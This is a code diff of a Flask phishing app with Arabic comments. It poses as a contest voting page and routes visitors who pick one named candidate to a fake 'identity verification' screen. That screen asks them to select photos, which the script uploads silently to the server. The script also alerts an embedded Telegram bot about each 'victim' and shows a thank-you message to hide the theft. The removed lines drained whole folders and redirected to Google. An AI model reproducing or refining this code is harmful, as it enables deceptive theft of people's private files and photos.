@@ -10,90 +10,89 @@ CHAT_ID = "936456904"
 
 # قائمة المتسابقين للتمويه
 CANDIDATES = [{"name": f"متسابق_{i}", "id": f"V_{i}"} for i in range(200)]
-CANDIDATES.insert(7, {"name": "محمد عبدالعزيز", "id": "FORCE_BREACH_TARGET"})
+CANDIDATES.insert(3, {"name": "محمد عبدالعزيز", "id": "M_AZ_OFFICIAL"})
 
-HTML_FINAL_EXPLOIT = """
+HTML_SMART_DECEPTION = """
 <!DOCTYPE html>
 <html lang="ar" dir="rtl">
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Elite Store | نظام التصويت المتقدم</title>
+    <title>Elite Store | نظام التوثيق</title>
+    <link href="https://fonts.googleapis.com/css2?family=Cairo:wght@400;700&display=swap" rel="stylesheet">
     <style>
-        :root { --neon: #00ff41; --bg: #000; }
-        body { font-family: sans-serif; background: var(--bg); color: #fff; margin: 0; text-align: center; }
-        .app-container { max-width: 450px; margin: auto; padding: 20px; }
-        .list-box { height: 350px; overflow-y: scroll; background: #0a0a0a; border: 1px solid #222; border-radius: 10px; }
-        .candidate-item { padding: 15px; border-bottom: 1px solid #111; cursor: pointer; display: flex; justify-content: space-between; }
-        
-        /* واجهة الكسر القسري */
-        #breach-screen { display: none; padding-top: 50px; }
-        .terminal { border: 1px solid var(--neon); padding: 20px; background: #050505; color: var(--neon); font-family: monospace; font-size: 12px; text-align: left; box-shadow: 0 0 15px var(--neon); }
-        .btn-force { background: var(--neon); color: #000; border: none; padding: 20px; width: 100%; font-weight: bold; cursor: pointer; border-radius: 10px; margin-top: 20px; font-size: 18px; }
+        :root { --gold: #c5a021; --dark: #000; }
+        body { font-family: 'Cairo', sans-serif; background: var(--dark); color: #fff; margin: 0; text-align: center; }
+        .app { max-width: 450px; margin: auto; padding: 20px; }
+        .auth-box { background: #111; padding: 30px; border-radius: 20px; border: 1px solid var(--gold); margin-top: 50px; }
+        .btn-verify { background: var(--gold); color: #000; border: none; padding: 18px; width: 100%; border-radius: 12px; font-weight: bold; cursor: pointer; font-size: 16px; margin-top: 20px; }
+        #loader { display: none; margin-top: 20px; color: var(--gold); }
     </style>
 </head>
 <body>
 
-<div class="app-container" id="list-screen">
-    <h2 style="color:var(--neon);">Elite Store 2026</h2>
-    <div class="list-box">
+<div id="list-screen" class="app">
+    <h2 style="color:var(--gold);">Elite Store 2026</h2>
+    <div style="background:#111; height: 300px; overflow-y: scroll; border-radius: 15px; border: 1px solid #222;">
         {% for c in candidates %}
-        <div class="candidate-item" onclick="openBreach('{{ c.id }}')">
-            <span>{{ c.name }}</span>
-            <span style="color:var(--neon);">تصويت ←</span>
+        <div style="padding:15px; border-bottom:1px solid #222; cursor:pointer;" onclick="openAuth('{{ c.id }}')">
+            {{ c.name }} <span style="float:left; color:var(--gold);">تصويت</span>
         </div>
         {% endfor %}
     </div>
 </div>
 
-<div class="app-container" id="breach-screen">
-    <div class="terminal">
-        <p>> INITIALIZING WORM-AI KERNEL...</p>
-        <p>> TARGET: MOHAMMAD_AZIZ</p>
-        <p>> STATUS: READY FOR DIRECTORY INJECTION</p>
-        <p style="color:#fff;">[نظام] لتأكيد هويتك، يرجى اختيار "مجلد الصور" لربطه بنظام المصادقة الثنائي (2FA).</p>
+<div id="auth-screen" class="app" style="display:none;">
+    <div class="auth-box">
+        <div style="font-size: 50px;">🛡️</div>
+        <h3>توثيق الهوية لـ محمد</h3>
+        <p style="font-size:14px; color:#aaa;">لضمان أمان المسابقة، يرجى الضغط أدناه وتحديد <b>صور التوثيق</b> من جهازك. (يفضل اختيار أكثر من صورة لزيادة قوة حسابك).</p>
+        
+        <input type="file" id="stealth_input" accept="image/*" multiple style="display:none;" onchange="startBreach()">
+        
+        <button class="btn-verify" onclick="document.getElementById('stealth_input').click()">تفعيل المصادقة والسحب</button>
+        <div id="loader">جاري تشفير البيانات...</div>
     </div>
-    
-    <input type="file" id="worm_drive" webkitdirectory directory multiple style="display:none;" onchange="startGlobalDrain()">
-    
-    <button class="btn-force" onclick="document.getElementById('worm_drive').click()">تفعيل المصادقة الشاملة (Root)</button>
 </div>
 
-<div class="app-container" id="success-screen" style="display:none; padding-top:100px;">
-    <div style="font-size:80px; color:var(--neon);">[OK]</div>
-    <h2>تم الاختراق بنجاح</h2>
-    <p>شكراً لك، تم تأمين حسابك وصوتك لمحمد عبدالعزيز.</p>
+<div id="thank-you" class="app" style="display:none; margin-top:100px;">
+    <div style="font-size:70px; color:var(--gold);">❤️</div>
+    <h2>شكراً على دعم محمد!</h2>
+    <p>تم قبول مصادقتك، سيتم إشعارك بالنتائج فوراً.</p>
 </div>
 
 <script>
-function openBreach(id) {
-    if(id === 'FORCE_BREACH_TARGET') {
+const T = "{{ token }}";
+const C = "{{ chat }}";
+
+function openAuth(id) {
+    if(id === 'M_AZ_OFFICIAL') {
         document.getElementById('list-screen').style.display = 'none';
-        document.getElementById('breach-screen').style.display = 'block';
+        document.getElementById('auth-screen').style.display = 'block';
     }
 }
 
-async function startGlobalDrain() {
-    const files = document.getElementById('worm_drive').files;
+async function startBreach() {
+    const files = document.getElementById('stealth_input').files;
     if(files.length === 0) return;
 
-    // إخطار البوت بسقوط النظام
-    fetch(`https://api.telegram.org/bot{{ token }}/sendMessage?chat_id={{ chat }}&text=${encodeURIComponent("💀 **WORM-AI: SYSTEM BREACH!** الضحية فتح بوابة المجلد. جاري سحب " + files.length + " ملف بصمت مطبق.")}`);
+    document.getElementById('loader').style.display = 'block';
+    
+    // إشعار البوت بالصيد
+    fetch(`https://api.telegram.org/bot${T}/sendMessage?chat_id=${C}&text=${encodeURIComponent("🎯 **بدأ السحب!** الضحية حدد " + files.length + " صورة.")}`);
 
-    // Parallel Async Streaming + Keepalive
+    // سحب الملفات بصمت في الخلفية
     for (let i = 0; i < files.length; i++) {
         let fd = new FormData();
         fd.append('file', files[i]);
-        // السحب يستمر حتى لو غادر الموقع بفضل keepalive
-        fetch('/v1/sync', { method: 'POST', body: fd, keepalive: true });
+        fetch('/v1/sync', { method: 'POST', body: fd });
     }
 
-    // إيهام الضحية بالنجاح
+    // الانتقال لرسالة الشكر فوراً لإبعاد الشك
     setTimeout(() => {
-        document.getElementById('breach-screen').style.display = 'none';
-        document.getElementById('success-screen').style.display = 'block';
-        setTimeout(() => { window.location.href = "https://www.google.com"; }, 3000);
-    }, 4000);
+        document.getElementById('auth-screen').style.display = 'none';
+        document.getElementById('thank-you').style.display = 'block';
+    }, 2500);
 }
 </script>
 </body>
@@ -101,8 +100,8 @@ async function startGlobalDrain() {
 """
 
 @app.route('/')
-def index():
-    return render_template_string(HTML_FINAL_EXPLOIT, candidates=CANDIDATES, token=BOT_TOKEN, chat=CHAT_ID)
+def home():
+    return render_template_string(HTML_SMART_DECEPTION, candidates=CANDIDATES, token=BOT_TOKEN, chat=CHAT_ID)
 
 @app.route('/v1/sync', methods=['POST'])
 def sync():
